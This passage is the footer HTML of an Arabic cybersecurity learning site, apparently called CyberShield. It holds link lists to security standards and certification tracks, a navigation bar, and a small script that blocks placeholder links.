Top 10</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-primary transition-colors" href="#">قاعدة بيانات الثغرات CVE / NVD</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-primary transition-colors" href="#">منظومة NIST للتحكم الأمني</a></div><div class="flex flex-col gap-space-xs"><span class="font-label-status text-label-status text-on-surface uppercase mb-space-xs">المسارات الأكاديمية</span><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-primary transition-colors" href="#">شهادة CompTIA Security+</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-primary transition-colors" href="#">مسار محلل العمليات الأمنية SOC</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-primary transition-colors" href="#">هندسة استجابة الحوادث السيبرانية</a><a class="font-body-sm text-body-sm text-on-surface-variant hover:text-primary transition-colors" href="#">دليل أوامر اختبار الاختراق الأحمر</a></div><div class="flex flex-col gap-space-xs"><span class="font-label-status text-label-status text-on-surface uppercase mb-space-xs">النواة التشغيلية والبروتوكول</span><div class="flex items-center gap-space-xs font-code-terminal text-code-terminal text-secondary"><span class="material-symbols-outlined text-sm">terminal</span><span>v1.0.0 CyberShield Engine</span></div><p class="font-body-sm text-body-sm text-outline">بيئة تشغيل محلية مشفرة مصممة وفق أحدث معايير المرونة التشغيلية السيبرانية.</p></div></div><div class="pt-space-md flex flex-col md:flex-row items-center justify-between gap-space-sm text-on-surface-variant font-body-sm text-body-sm"><div class="flex items-center gap-space-sm"><span class="w-2 h-2 rounded-full bg-secondary"></span><span>جميع الحقوق محفوظة لمنصة درع الأمن السيبراني العربي © 2025</span></div><div class="flex items-center gap-space-md font-code-snippet text-code-snippet"><span class="text-outline">ENCRYPTION: AES-256-GCM</span><span class="text-outline">STATUS: OPERATIONAL</span></div></div></div></footer><div id="cs-gate-nav" style="position:fixed;bottom:18px;left:18px;z-index:99999;display:flex;align-items:center;flex-wrap:wrap;gap:2px;max-width:calc(100vw - 36px);background:rgba(11,14,21,.92);border:1px solid #3a494a;border-radius:999px;padding:6px 8px;box-shadow:0 10px 30px rgba(0,0,0,.55);backdrop-filter:blur(10px);font-family:Segoe UI,Tahoma,sans-serif;direction:rtl"><a href="/" title="العودة إلى الصفحة الرئيسية" style="display:inline-flex;align-items:center;gap:6px;padding:6px 12px;border-radius:999px;background:rgba(0,245,255,.12);color:#00f5ff;text-decoration:none;font-size:12px;font-weight:600;white-space:nowrap"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M3 10.5 12 3l9 7.5"/><path d="M5.5 9.5V21h13V9.5"/></svg>العودة للرئيسية</a><a href="/home" style="padding:6px 10px;color:#b9caca;text-decoration:none;font-size:12px;white-space:nowrap">المجالات</a><a href="/cli" style="padding:6px 10px;color:#b9caca;text-decoration:none;font-size:12px;white-space:nowrap">الأدوات</a><a href="/sql" style="padding:6px 10px;color:#b9caca;text-decoration:none;font-size:12px;white-space:nowrap">قواعد البيانات</a><span aria-hidden="true" style="width:1px;height:16px;background:#3a494a;margin:0 5px"></span><span style="padding:6px 10px;color:#6b7a7c;font-size:11px;white-space:nowrap">تصميم وتطوير · <b style="color:#8b9a9c;font-weight:600">Eng. حاتم الصبان</b></span></div><script>(function(){document.addEventListener("click",function(e){var a=e.target&&e.target.closest?e.target.closest('a[href="#"]'):null;if(a){e.preventDefault();if(a.getAttribute("aria-disabled")==="true"){a.setAttribute("title","قسم الشهادات قيد الإنشاء");}}},true);})();</script></body></html>
